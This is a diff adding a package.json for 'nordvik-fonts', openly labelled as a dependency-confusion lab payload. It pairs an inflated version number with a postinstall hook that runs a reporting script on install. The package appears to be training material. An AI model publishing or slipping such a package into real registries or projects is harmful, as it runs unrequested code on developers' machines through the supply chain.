@@ -1,0 +1,10 @@
+{
+  "name": "nordvik-fonts",
+  "version": "2.99.0",
+  "description": "Lab payload (A08 dependency confusion): reports where it was installed.",
+  "main": "index.js",
+  "license": "MIT",
+  "scripts": {
+    "postinstall": "node report.js"
+  }
+}
